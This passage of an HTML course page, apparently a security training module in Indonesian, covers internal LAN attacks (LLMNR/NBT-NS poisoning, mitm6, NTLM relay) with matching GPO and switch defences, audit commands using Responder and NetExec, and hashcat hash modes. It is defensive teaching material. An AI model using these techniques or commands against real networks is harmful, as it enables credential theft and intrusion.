@@ -1,0 +1,1457 @@
+<style>
+#rtsec4 .rt4-grid3 { display:grid; grid-template-columns:repeat(auto-fit,minmax(220px,1fr)); gap:12px; margin:18px 0; }
+#rtsec4 .rt4-kpi {
+  background:var(--bg2); border:1px solid var(--border); border-radius:11px; padding:14px 16px;
+}
+#rtsec4 .rt4-kpi-lbl {
+  font-family:'IBM Plex Mono',monospace; font-size:10px; text-transform:uppercase;
+  letter-spacing:.06em; color:var(--text3); margin-bottom:4px;
+}
+#rtsec4 .rt4-kpi-val {
+  font-family:'IBM Plex Mono',monospace; font-size:18px; font-weight:600; color:var(--text);
+}
+#rtsec4 .rt4-kpi-sub { font-size:12px; color:var(--text2); margin-top:4px; line-height:1.45; }
+#rtsec4 .rt4-form-grid {
+  display:grid; grid-template-columns:repeat(auto-fit,minmax(190px,1fr)); gap:12px; margin-bottom:14px;
+}
+#rtsec4 .rt4-field label {
+  display:block; font-family:'IBM Plex Mono',monospace; font-size:10.5px; color:var(--text3);
+  text-transform:uppercase; letter-spacing:.05em; margin-bottom:5px;
+}
+#rtsec4 .rt4-select, #rtsec4 .rt4-num {
+  width:100%; background:var(--bg); border:1px solid var(--border2); border-radius:7px;
+  color:var(--text); padding:8px 10px; font-family:'IBM Plex Mono',monospace; font-size:12px; outline:none;
+}
+#rtsec4 .rt4-select:focus, #rtsec4 .rt4-num:focus { border-color:rgba(248,113,113,.65); }
+#rtsec4 .rt4-card-list { display:flex; flex-direction:column; gap:8px; }
+#rtsec4 .rt4-item-row {
+  display:flex; align-items:center; gap:10px; padding:10px 12px; border-radius:9px;
+  cursor:pointer; border:1px solid var(--border); background:var(--bg3); transition:border-color .15s, background .15s;
+}
+#rtsec4 .rt4-item-row:hover { border-color:rgba(248,113,113,.45); }
+#rtsec4 .rt4-item-row.selected { border-color:rgba(248,113,113,.75); background:rgba(248,113,113,.09); }
+#rtsec4 .rt4-detail-box {
+  background:var(--bg3); border:1px solid var(--border2); border-radius:10px; padding:16px;
+}
+#rtsec4 .rt4-meta-lbl {
+  font-family:'IBM Plex Mono',monospace; font-size:10px; color:var(--text3);
+  text-transform:uppercase; letter-spacing:.05em; margin:11px 0 4px;
+}
+#rtsec4 .rt4-chk-bar { display:flex; align-items:center; gap:10px; flex-wrap:wrap; margin-bottom:10px; }
+#rtsec4 .rt4-step-pill {
+  display:inline-flex; align-items:center; gap:6px; font-family:'IBM Plex Mono',monospace;
+  font-size:10.5px; padding:3px 9px; border-radius:999px;
+  background:rgba(248,113,113,.1); color:#fca5a5; border:1px solid rgba(248,113,113,.25);
+}
+#rtsec4 .rt4-inline-note {
+  font-size:12px; color:var(--text3); line-height:1.55; margin-top:8px;
+}
+</style>
+
+<section class="cs p4" id="rtsec4">
+<div class="fase-intro" id="rtfi4">
+  <div class="sh">
+    <div class="sbadge">04</div>
+    <div>
+      <div class="stitle">Fase 4 — Jaringan Internal, Audit Password &amp; Privilege Escalation</div>
+      <div class="sdesc">Begitu penguji berizin memperoleh satu pijakan awal (<em>foothold</em>) di dalam jaringan kantor <code>10.10.20.0/24</code>, perimeter eksternal tidak lagi membatasi. Fase ini membedah secara mendalam serangan protokol broadcast LAN (ARP, LLMNR, NBT-NS, mDNS, mitm6) dan NTLM Relay, format hash serta strategi audit password <em>offline</em> dengan Hashcat, manajemen framework eksploitasi dan shell aman, hingga metodologi eskalasi hak lokal (<em>Privilege Escalation</em>) tingkat praktisi di Linux maupun Windows.</div>
+      <div class="smeta">
+        <span class="mc">5 Modul (4.1–4.5)</span>
+        <span class="mc">Indeks Topik 15–19</span>
+        <span class="mc">Lab &amp; RoE Only (corp.lab)</span>
+        <span class="mc">Prerequisite: Fase 3</span>
+      </div>
+    </div>
+  </div>
+  <div class="snav">
+    <a class="snavi" href="#rt4a">4.1 Internal Network Attacks</a>
+    <a class="snavi" href="#rt4b">4.2 Password &amp; Hashcat</a>
+    <a class="snavi" href="#rt4c">4.3 Exploitation &amp; Safe Shells</a>
+    <a class="snavi" href="#rt4d">4.4 Linux PrivEsc Deep-Dive</a>
+    <a class="snavi" href="#rt4e">4.5 Windows PrivEsc Deep-Dive</a>
+  </div>
+  <div class="topic-nav">
+    <div class="topic-nav-info">
+      <div class="topic-nav-counter">5 topik · Fase 04</div>
+      <div class="topic-nav-title">Mulai dari: 4.1 Internal Network Attacks (ARP, LLMNR, mitm6 &amp; NTLM Relay)</div>
+    </div>
+    <div class="topic-nav-btns">
+      <button class="tnbtn" onclick="goToPage('rtfi3')">← Fase 3</button>
+      <button class="tnbtn primary" onclick="goTo(15)">Mulai Fase 4 →</button>
+    </div>
+  </div>
+</div><!-- /rtfi4 -->
+
+<!-- =========================================================================
+     4.1 INTERNAL NETWORK ATTACKS
+     ========================================================================= -->
+<div class="sub" id="rt4a">
+  <div class="subtit"><span class="ac">4.1</span> Internal Network Attacks <span class="subid">// ARP, LLMNR/NBT-NS/mDNS, mitm6, NTLM Relay &amp; GPO/Switch Hardening</span></div>
+
+  <div class="prose">
+    <p>Sebagian besar anggaran keamanan organisasi habis di perimeter — firewall NGFW, WAF, dan VPN — sementara <strong>lapisan LAN internal</strong> sering beroperasi dengan asumsi kepercayaan implisit (<em>implicit trust</em>) warisan tahun 1990-an. Protokol seperti <code>ARP</code>, <code>LLMNR</code>, <code>NBT-NS</code>, <code>mDNS</code>, dan mekanisme <code>DHCPv6</code> tidak memiliki autentikasi kriptografis bawaan. Siapa pun yang tersambung ke VLAN yang sama (baik lewat colokan RJ-45, Wi-Fi korporat tanpa isolasi klien, maupun satu workstation <code>10.10.20.42</code> yang terkompromi) dapat menyamar sebagai gateway atau server tujuan.</p>
+
+    <p>Penting untuk membedakan <strong>dua kelas dampak</strong>: (1) <em>credential capture</em> — memanen hash tantangan-respons <strong>NetNTLMv2</strong> untuk diuji kekuatannya secara <em>offline</em>, dan (2) <em>authentication relay</em> — meneruskan autentikasi yang tertangkap secara <em>real-time</em> ke target lain (SMB atau LDAP) tanpa perlu mengetahui plaintext password sama sekali. Pada jaringan <code>corp.lab</code> tanpa <strong>SMB Signing</strong>, <strong>LDAP Signing</strong>, atau <strong>Channel Binding (EPA)</strong>, satu salah ketik nama host dapat berujung pada kompromi server produksi dalam hitungan detik.</p>
+
+    <h4>Anatomi Mekanisme Serangan LAN &amp; Pasangan Pertahanan Konkret</h4>
+  </div>
+
+  <div style="overflow-x:auto">
+    <table class="rt">
+      <thead>
+        <tr>
+          <th>Teknik / Protokol</th>
+          <th>Port / Multicast</th>
+          <th>Mekanisme Serangan (Lab)</th>
+          <th>Pertahanan Konkret (GPO / Switch)</th>
+          <th>Sinyal Deteksi Blue Team</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td>ARP Spoofing</td>
+          <td>Layer 2 (EtherType <code>0x0806</code>)</td>
+          <td>Mengirim balasan ARP palsu (<em>gratuitous ARP</em>) agar korban mengira MAC penyerang adalah default gateway <code>10.10.20.1</code> (Man-in-the-Middle).</td>
+          <td>Switch: aktifkan <strong>DAI</strong> (Dynamic ARP Inspection) + <strong>DHCP Snooping</strong> + Port Security + 802.1X.</td>
+          <td>1 MAC mengklaim banyak IP atau MAC gateway berubah berulang dalam log switch / Zeek.</td>
+        </tr>
+        <tr>
+          <td>LLMNR Poisoning</td>
+          <td>UDP <code>5355</code> (<code>224.0.0.252</code>)</td>
+          <td>Saat DNS gagal (mis. salah ketik <code>\\filesvr-bak</code>), Windows fallback ke LLMNR multicast. Penyerang (<em>Responder</em>) menjawab dengan IP miliknya untuk memanen hash NetNTLMv2.</td>
+          <td>GPO: <em>Computer Config → Admin Templates → Network → DNS Client → Turn off multicast name resolution = Enabled</em>.</td>
+          <td>Host workstation non-server membalas banyak query LLMNR unik dengan IP tunggal.</td>
+        </tr>
+        <tr>
+          <td>NBT-NS Poisoning</td>
+          <td>UDP <code>137</code> (Broadcast)</td>
+          <td>Fallback NetBIOS over TCP/IP setelah LLMNR gagal. Sangat agresif pada sistem warisan dan skrip login lama; memicu permintaan SMB dengan autentikasi NTLM.</td>
+          <td>DHCP Option <code>0x2</code> (Disable NetBIOS) atau skrip GPO/PowerShell menyetel <code>NetbiosOptions = 2</code> per NIC.</td>
+          <td>Trafik broadcast UDP 137 melonjak dan respons tak sah dari host non-WINS.</td>
+        </tr>
+        <tr>
+          <td>mDNS Poisoning</td>
+          <td>UDP <code>5353</code> (<code>224.0.0.251</code>)</td>
+          <td>Resolusi nama lokal (macOS, Linux Avahi, IoT, sebagian Windows 10/11). Responder atau rogue mDNS responder membelokkan layanan lokal/printer/HTTP.</td>
+          <td>GPO Windows: matikan mDNS (<code>EnableMDNS = 0</code> di Registry <code>DNSClient</code>); blokir multicast antar-klien via Wi-Fi isolation / PVLAN.</td>
+          <td>Balasan mDNS SRV/A dari endpoint tak dikenal atau lonjakan SMB dari klien.</td>
+        </tr>
+        <tr>
+          <td>IPv6 / mitm6 + WPAD</td>
+          <td>UDP <code>546/547</code>, ICMPv6 RA</td>
+          <td>Windows secara default memprioritaskan <strong>IPv6</strong>. <em>mitm6</em> menjawab DHCPv6 palsu, mengambil alih DNS resolver IPv6 korban, lalu menginjeksi file <strong>WPAD</strong> agar browser mengirim kredensial NTLM ke proxy penyerang.</td>
+          <td>Switch L2/L3: aktifkan <strong>RA Guard</strong> &amp; <strong>DHCPv6 Guard</strong>. GPO: matikan WPAD (<code>WinHttpAutoProxySvc</code> / DNS block) atau nonaktifkan IPv6 secara terkelola jika tidak dipakai.</td>
+          <td>Rogue Router Advertisement (RA) atau DHCPv6 Offer dari port akses workstation.</td>
+        </tr>
+        <tr>
+          <td>NTLM Relay (SMB)</td>
+          <td>TCP <code>445</code></td>
+          <td>Meneruskan handshake NTLM korban ke server SMB lain yang tidak mewajibkan signing (<em>ntlmrelayx</em>) untuk menjalankan perintah sebagai akun berhak admin lokal.</td>
+          <td>GPO wajib: <strong>Microsoft network server: Digitally sign communications (always) = Enabled</strong> (wajib default di domain modern!).</td>
+          <td>Koneksi SMB <code>445</code> antar-workstation dan Event <code>4624</code> Logon Type 3 dari IP tak lazim.</td>
+        </tr>
+        <tr>
+          <td>NTLM Relay (LDAP/S)</td>
+          <td>TCP <code>389</code> / <code>636</code></td>
+          <td>Merelay autentikasi komputer (mis. dari PetitPotam/mitm6) ke Domain Controller LDAP untuk menambah hak <em>RBCD</em> atau membuat akun komputer baru (<em>MachineAccountQuota</em>).</td>
+          <td>GPO DC: <strong>LDAP Signing = Require signing</strong> &amp; <strong>LDAP Channel Binding = Always (EPA)</strong>; set <code>ms-DS-MachineAccountQuota = 0</code>.</td>
+          <td>Event ID <code>2886/2889</code> (unsigned LDAP bind) dan <code>4741</code> (akun komputer baru tak terjadwal).</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <div class="viz-wrap">
+    <div class="viz-title">Diagram Arsitektur — Alur LLMNR / mitm6 → NTLM Relay vs Hardening GPO &amp; EPA</div>
+    <div class="viz-body">
+      <div class="cs-svg-scroll cs-svg-wide">
+        <svg viewBox="0 0 860 296" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="Diagram alur serangan LLMNR dan mitm6 ke NTLM Relay dibandingkan dengan kontrol GPO SMB Signing dan LDAP Channel Binding">
+          <rect x="6" y="6" width="848" height="284" rx="12" fill="#0d0e14" stroke="rgba(255,255,255,0.08)"/>
+          <text x="24" y="28" font-family="IBM Plex Mono, monospace" font-size="10.5" fill="#9ca3af">LAN CORP.LAB (10.10.20.0/24) — MENGAPA RELAY LEBIH BERBAHAYA DARI SEKADAR CAPTURE HASH</text>
+
+          <!-- Victim -->
+          <rect x="24" y="68" width="160" height="122" rx="10" fill="#1b1c26" stroke="#60a5fa" stroke-width="1.6"/>
+          <text x="104" y="92" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="9" fill="#93c5fd">KORBAN (CLIENT)</text>
+          <text x="104" y="114" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="13" font-weight="700" fill="#f3f4f6">wks-hr04</text>
+          <text x="104" y="132" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="9" fill="#cbd5e1">10.10.20.42</text>
+          <text x="104" y="152" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#9ca3af">Typo: \\filesrv-bk</text>
+          <text x="104" y="168" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#fde68a">WPAD / IPv6 ON</text>
+
+          <!-- Attacker Relay -->
+          <rect x="330" y="54" width="200" height="150" rx="10" fill="#231215" stroke="#f87171" stroke-width="1.8"/>
+          <text x="430" y="77" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="9" fill="#fca5a5">INTERCEPT &amp; RELAY (LAB)</text>
+          <text x="430" y="100" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="13" font-weight="700" fill="#fee2e2">kali-lab (10.10.20.88)</text>
+          <text x="430" y="120" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.6" fill="#fca5a5">1. Responder / mitm6</text>
+          <text x="430" y="137" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.6" fill="#fca5a5">2. ntlmrelayx (NO crack!)</text>
+          <rect x="352" y="152" width="156" height="36" rx="6" fill="#170d10" stroke="rgba(248,113,113,0.4)"/>
+          <text x="430" y="167" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8" fill="#d1d5db">Tantangan (Challenge)</text>
+          <text x="430" y="180" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8" fill="#fca5a5">diteruskan real-time</text>
+
+          <!-- Target Server -->
+          <rect x="668" y="48" width="168" height="78" rx="10" fill="#1d1822" stroke="#f59e0b" stroke-width="1.6"/>
+          <text x="752" y="70" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.8" fill="#fde68a">TARGET SMB (:445)</text>
+          <text x="752" y="90" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="12.5" font-weight="700" fill="#f3f4f6">app-srv02</text>
+          <text x="752" y="109" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#fca5a5">Signing: NOT required</text>
+
+          <!-- Target DC LDAP -->
+          <rect x="668" y="140" width="168" height="78" rx="10" fill="#1d1822" stroke="#a78bfa" stroke-width="1.6"/>
+          <text x="752" y="162" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.8" fill="#c4b5fd">TARGET LDAP (:389/:636)</text>
+          <text x="752" y="182" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="12.5" font-weight="700" fill="#f3f4f6">dc01.corp.lab</text>
+          <text x="752" y="201" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#fca5a5">EPA / Signing: OFF</text>
+
+          <!-- Arrows Victim <-> Attacker -->
+          <line x1="184" y1="108" x2="328" y2="108" stroke="#60a5fa" stroke-width="2" stroke-dasharray="5 3"/>
+          <polygon points="328,108 320,104 320,112" fill="#60a5fa"/>
+          <text x="256" y="100" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8" fill="#93c5fd">LLMNR / DHCPv6 Query</text>
+
+          <line x1="330" y1="146" x2="186" y2="146" stroke="#f87171" stroke-width="2"/>
+          <polygon points="186,146 194,142 194,150" fill="#f87171"/>
+          <text x="258" y="161" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8" fill="#fca5a5">Spoof Reply → NTLM Auth</text>
+
+          <!-- Arrows Attacker -> Targets -->
+          <path d="M 530 104 C 585 104, 608 87, 666 87" fill="none" stroke="#f59e0b" stroke-width="2.2"/>
+          <polygon points="666,87 658,83 658,91" fill="#f59e0b"/>
+          <text x="598" y="77" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8" fill="#fde68a">Relay SMB</text>
+
+          <path d="M 530 156 C 585 156, 608 179, 666 179" fill="none" stroke="#a78bfa" stroke-width="2.2"/>
+          <polygon points="666,179 658,175 658,183" fill="#a78bfa"/>
+          <text x="598" y="191" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8" fill="#c4b5fd">Relay LDAP/RBCD</text>
+
+          <!-- Defense Layer Bar -->
+          <rect x="24" y="232" width="812" height="44" rx="8" fill="#0f2319" stroke="rgba(74,222,128,0.4)" stroke-width="1.2"/>
+          <text x="42" y="251" font-family="IBM Plex Mono, monospace" font-size="9.5" font-weight="600" fill="#86efac">✓ 4 TITIK PUTUS WAJIB (DEFENSE-IN-DEPTH):</text>
+          <text x="42" y="267" font-family="IBM Plex Mono, monospace" font-size="8.6" fill="#d1fae5">[1] Switch: DAI + DHCP Snooping + RA Guard    [2] Klien: Disable LLMNR/NBT-NS/mDNS/WPAD    [3] Server: SMB Signing Required    [4] DC: LDAP Signing + EPA (Always)</text>
+        </svg>
+      </div>
+    </div>
+  </div>
+
+  <div class="prose">
+    <h4>Mengapa LDAP Channel Binding (EPA) &amp; SMB Signing Mematahkan Relay Secara Fundamental?</h4>
+    <p><strong>SMB Signing</strong> menandatangani setiap paket SMB dengan <em>session key</em> yang diturunkan dari rahasia user; penyerang di tengah tidak mengetahui password/hash user sehingga tidak dapat memalsukan signature pada perintah jahat yang ia suntikkan. Pada LDAPS (TLS), <strong>Channel Binding (Extended Protection for Authentication / EPA)</strong> mengikat pesan autentikasi NTLM ke hash sertifikat kanal TLS ujung-ke-ujung (<em>TLS channel binding token</em>). Jika penyerang menyisipkan diri di tengah, kanal TLS antara korban↔penyerang berbeda dengan penyerang↔DC, sehingga DC langsung menolak autentikasi relay tersebut.</p>
+  </div>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">Shell / PS</span><span class="cf">internal_lan_audit_and_gpo.sh</span></div>
+    <div class="cbb"><pre><span class="cm"># 1. Audit PASIF broadcast LAN (wajib -A agar TIDAK meracuni paket klien!)</span>
+<span class="fn">sudo responder</span> -I eth0 -A -v
+
+<span class="cm"># 2. Audit apakah target subnet SMB mewajibkan SMB Signing (NetExec, read-only check)</span>
+<span class="fn">nxc smb</span> 10.10.20.0/24 --gen-relay-list smb_signing_false.txt
+
+<span class="cm"># 3. Audit apakah LDAP Signing &amp; Channel Binding aktif di DC01 (PowerShell pada DC)</span>
+<span class="fn">Get-ItemProperty</span> <span class="st">"HKLM:\SYSTEM\CurrentControlSet\Services\NTDS\Parameters"</span> |
+  <span class="fn">Select-Object</span> LDAPServerIntegrity, LdapEnforceChannelBinding
+<span class="cm"># Ideal: LDAPServerIntegrity = 2 (Require), LdapEnforceChannelBinding = 2 (Always)</span>
+
+<span class="cm"># 4. Cek nilai MachineAccountQuota (ideal: 0 agar user biasa tak bisa membuat computer object)</span>
+<span class="fn">Get-ADObject</span> -Identity (Get-ADDomain).DistinguishedName -Properties ms-DS-MachineAccountQuota |
+  <span class="fn">Select-Object</span> Name, ms-DS-MachineAccountQuota</pre></div>
+  </div>
+
+  <div class="cmp">
+    <div class="cmpc bad">
+      <div class="cmph">✕ Baseline LAN Default (Sangat Rentan Relay)</div>
+      <div class="cmpb"><pre>LLMNR / NBT-NS / mDNS : Aktif di semua VLAN
+IPv6 + WPAD           : Default aktif tanpa RA Guard
+SMB Signing (Server)  : Not Required (bisa di-relay)
+LDAPServerIntegrity   : 1 (Negotiate — downgrade!)
+LdapEnforceChannelBnd : 0 (Never — LDAPS bisa di-relay)
+MachineAccountQuota   : 10 (user bisa bikin komputer!)</pre></div>
+    </div>
+    <div class="cmpc good">
+      <div class="cmph">✓ Hardening GPO + Switch Enterprise (Terkunci)</div>
+      <div class="cmpb"><pre>LLMNR / NBT-NS / mDNS : Off (GPO + DHCP opt 0x2)
+Switch L2             : DAI + DHCP Snooping + RA Guard
+SMB Signing (Client/S): Always Required (GPO)
+LDAPServerIntegrity   : 2 (Require Signing)
+LdapEnforceChannelBnd : 2 (Always / EPA Required)
+MachineAccountQuota   : 0 (delegasi terpusat Tier 0)</pre></div>
+    </div>
+  </div>
+
+  <div class="viz-wrap">
+    <div class="viz-title">Interactive Lab — Internal LAN Attack &amp; GPO/Switch Hardening Simulator (corp.lab)</div>
+    <div class="viz-body">
+      <p style="font-size:13px;color:var(--text2);margin-bottom:12px;">Aktifkan kontrol pertahanan GPO &amp; switch L2 di bawah ini untuk melihat paket simulasi mana yang <strong>berhasil memanen/merelay</strong> dan mana yang <strong>gagal diblokir</strong>. Klik baris paket untuk membaca detail protokol dan lokasi perbaikan.</p>
+      <div class="cs-ctrl-row" id="rt4_lan_toggles">
+        <button class="cs-pill-btn" data-def="dai" aria-pressed="false">○ Switch DAI + RA Guard</button>
+        <button class="cs-pill-btn" data-def="llmnr" aria-pressed="false">○ Disable LLMNR/NBT-NS/mDNS</button>
+        <button class="cs-pill-btn" data-def="smb" aria-pressed="false">○ Require SMB Signing</button>
+        <button class="cs-pill-btn" data-def="ldap" aria-pressed="false">○ LDAP Signing + EPA</button>
+        <span style="margin-left:auto;" class="cs-badge-red" id="rt4_lan_badge">6/6 SERANGAN BERHASIL</span>
+      </div>
+      <div class="cs-meter-track" style="margin-bottom:14px;">
+        <div class="cs-meter-fill" id="rt4_lan_meter" style="width:100%;background:var(--coral);"></div>
+      </div>
+      <div style="overflow-x:auto;border:1px solid var(--border);border-radius:10px;margin-bottom:12px;">
+        <table class="rt" style="margin:0;">
+          <thead>
+            <tr>
+              <th>#</th>
+              <th>Sumber → Tujuan</th>
+              <th>Protokol</th>
+              <th>Vektor Serangan</th>
+              <th>Hasil Saat Ini</th>
+            </tr>
+          </thead>
+          <tbody id="rt4_lan_tbody"></tbody>
+        </table>
+      </div>
+      <div class="cs-console" id="rt4_lan_detail">Klik salah satu baris skenario di atas untuk melihat penjelasan paket, Event ID Windows, dan konfigurasi GPO/switch penangkalnya.</div>
+    </div>
+  </div>
+
+  <div class="callout info">
+    <span class="cico">🔎</span>
+    <div class="ctxt">
+      <strong>Catatan Modern: NTLM Deprecation &amp; Extended Protection (Dec 2026)</strong>
+      Microsoft terus mendorong penghapusan bertahap NTLM ke arah <strong>Kerberos (termasuk IAKerb dan Local KDC)</strong>. Selama masa transisi, audit log <code>Microsoft-Windows-NTLM/Operational</code> Event ID <code>8001–8004</code> terlebih dulu sebelum memblokir NTLM total agar aplikasi warisan (printer/ERP lama) tidak mendadak lumpuh.
+    </div>
+  </div>
+
+  <div class="cc">
+    <h3>Ringkasan &amp; Latihan Modul 4.1</h3>
+    <p>Protokol broadcast lokal tanpa autentikasi mengubah kesalahan ketik hostname atau default IPv6 menjadi pintu masuk pencurian NetNTLMv2 dan relay autentikasi real-time. Kombinasi kontrol Layer 2 (DAI, DHCP Snooping, RA Guard) dan Layer 7 GPO (disable LLMNR/NBT-NS/mDNS, SMB Signing, LDAP Signing + EPA) menutup seluruh rantai serangan.</p>
+    <ul>
+      <li><strong>Latihan 1:</strong> Pada simulator di atas, aktifkan hanya <em>Require SMB Signing</em>. Serangan relay mana yang masih tembus dan mengapa?</li>
+      <li><strong>Latihan 2:</strong> Jelaskan perbedaan <code>LdapEnforceChannelBinding = 1</code> (When Supported) vs <code>2</code> (Always) ketika berhadapan dengan klien LDAPS lama.</li>
+      <li><strong>Latihan 3:</strong> Di lab VM terisolasi, jalankan <code>sudo responder -I eth0 -A</code> lalu coba resolve hostname fiktif dari klien lab untuk mengamati fallback DNS → LLMNR → NBT-NS di Wireshark.</li>
+    </ul>
+  </div>
+</div><!-- /rt4a -->
+
+<!-- =========================================================================
+     4.2 PASSWORD AUDITING, HASH FORMATS & HASHCAT RULES/MASKS
+     ========================================================================= -->
+<div class="sub" id="rt4b">
+  <div class="subtit"><span class="ac">4.2</span> Password Auditing, Hash Formats &amp; Hashcat Rules/Masks <span class="subid">// NTLM, NetNTLMv2, TGS 13100, Argon2id &amp; matematika GPU</span></div>
+
+  <div class="prose">
+    <p>Audit kekuatan password yang profesional dilakukan secara <strong>offline</strong> (berdasarkan izin tertulis dalam RoE) terhadap dump hash dari lab, database aplikasi, atau hasil pengujian autentikasi — <em>bukan</em> dengan brute-force agresif ke server login produksi yang berisiko memicu <em>mass account lockout</em> atau DoS. Pemahaman mendalam terhadap <strong>format hash</strong>, <strong>mode serangan Hashcat</strong>, dan <strong>matematika entropi GPU</strong> membedakan seorang auditor senior dari pemula yang sekadar menjalankan wordlist default secara buta.</p>
+
+    <h4>Peta Format Hash Populer &amp; Perilaku Kriptografisnya</h4>
+  </div>
+
+  <div style="overflow-x:auto">
+    <table class="rt">
+      <thead>
+        <tr>
+          <th>Format Hash</th>
+          <th>Hashcat <code>-m</code></th>
+          <th>Karakteristik / Contoh Awalan</th>
+          <th>Kecepatan GPU (Orde Relatif)</th>
+          <th>Rekomendasi Defensif</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td>NTLM (NT Hash)</td>
+          <td><code>1000</code></td>
+          <td>32 hex tanpa salt, MD4 atas UTF-16LE (cth. <code>8846f7eaee8fb117...</code>).</td>
+          <td><span class="cs-badge-red">Sangat Cepat (puluhan&ndash;ratusan GH/s)</span></td>
+          <td>Batasi akses NTDS, wajibkan MFA FIDO2, passphrase &ge;14 char, transisi ke Kerberos.</td>
+        </tr>
+        <tr>
+          <td>NetNTLMv2</td>
+          <td><code>5600</code></td>
+          <td>Format <code>user::DOM:chal:NTProofStr:blob</code>; hasil Responder (bukan Pass-the-Hash!).</td>
+          <td><span class="cs-badge-amber">Cepat (ratusan MH/s&ndash;GH/s)</span></td>
+          <td>Matikan LLMNR/NBT-NS/WPAD, kurangi eksposur NTLM, gunakan SMB/LDAP Signing.</td>
+        </tr>
+        <tr>
+          <td>Kerberoast (RC4)</td>
+          <td><code>13100</code></td>
+          <td><code>$krb5tgs$23$*user$realm$spn*$...</code>; TGS memakai enkripsi lemah RC4-HMAC.</td>
+          <td><span class="cs-badge-amber">Cepat (puluhan&ndash;ratusan MH/s)</span></td>
+          <td>Ganti ke <strong>gMSA</strong> (password acak 240 byte) &amp; matikan RC4 (paksa AES-256).</td>
+        </tr>
+        <tr>
+          <td>Kerberoast (AES256)</td>
+          <td><code>19700</code></td>
+          <td><code>$krb5tgs$18$...</code>; menggunakan PBKDF2-HMAC-SHA1 (4096 iterasi).</td>
+          <td><span class="cs-badge-blue">Jauh Lebih Lambat (ratusan kH/s&ndash;MH/s)</span></td>
+          <td>Tetap wajib password &ge;25 char acak atau gMSA karena tetap bisa diuji offline.</td>
+        </tr>
+        <tr>
+          <td>AS-REP Roast</td>
+          <td><code>18200</code></td>
+          <td><code>$krb5asrep$23$user@REALM:...</code>; akun tanpa pre-authentication.</td>
+          <td><span class="cs-badge-amber">Cepat (puluhan MH/s)</span></td>
+          <td>Wajib aktifkan Kerberos pre-authentication di seluruh objek user AD!</td>
+        </tr>
+        <tr>
+          <td>DCC2 (MSCache2)</td>
+          <td><code>2100</code></td>
+          <td><code>$DCC2$10240#user#...</code>; cache domain logon Windows (10.240 iterasi PBKDF2).</td>
+          <td><span class="cs-badge-blue">Sedang&ndash;Lambat (puluhan kH/s)</span></td>
+          <td>Masukkan admin ke grup <em>Protected Users</em> &amp; turunkan <code>CachedLogonsCount</code>.</td>
+        </tr>
+        <tr>
+          <td>SHA-512crypt</td>
+          <td><code>1800</code></td>
+          <td><code>$6$salt$hash</code>; format umum <code>/etc/shadow</code> Linux lama.</td>
+          <td><span class="cs-badge-blue">Lambat (puluhan&ndash;ratusan kH/s)</span></td>
+          <td>Migrasi ke <code>yescrypt</code> (<code>$y$</code>) atau Argon2id; kunci SSH key-only.</td>
+        </tr>
+        <tr>
+          <td>bcrypt</td>
+          <td><code>3200</code></td>
+          <td><code>$2b$12$...</code> (cost factor <code>12</code> = 2<sup>12</sup> iterasi Blowfish).</td>
+          <td><span class="cs-badge-green">Sangat Lambat (puluhan kH/s)</span></td>
+          <td>Gunakan cost factor &ge;12 (sesuai anggaran latensi login ~100–300 ms).</td>
+        </tr>
+        <tr>
+          <td>Argon2id</td>
+          <td><code>34000</code>*</td>
+          <td><code>$argon2id$v=19$m=65536,t=3,p=1$...</code> (*dukungan Hashcat modern / versi 7+/8+).</td>
+          <td><span class="cs-badge-green">Memory-Hard (ratusan H/s)</span></td>
+          <td>Standar emas OWASP Password Storage 2026 (memory-hard melawan GPU/ASIC!).</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <div class="prose">
+    <h4>Strategi Hashcat: Rules, Masks &amp; Hybrid Attacks</h4>
+    <p>Manusia jarang memilih password benar-benar acak — mereka memakai pola prediktif seperti <em>Musim + Tahun + Simbol</em> (<code>Jakarta2026!</code>, <code>P@ssw0rd123</code>). Hashcat memanfaatkan perilaku ini melalui kombinasi <em>attack mode</em> (<code>-a</code>):</p>
+    <ul>
+      <li><strong><code>-a 0</code> Straight + Rules (<code>-r</code>):</strong> Memadukan wordlist ringkas dengan aturan mutasi (kapitalisasi huruf pertama, append <code>2024–2026</code>, leetspeak <code>a→@</code>, <code>o→0</code>). Aturan <code>best64.rule</code> sangat cepat sebagai baseline; <code>OneRuleToRuleThemStill</code> atau <code>dive.rule</code> lebih agresif.</li>
+      <li><strong><code>-a 1</code> Combinator:</strong> Menggabungkan dua wordlist (mis. nama kota + nama bulan atau kata kerja + kata benda) untuk menemukan passphrase lemah dua kata.</li>
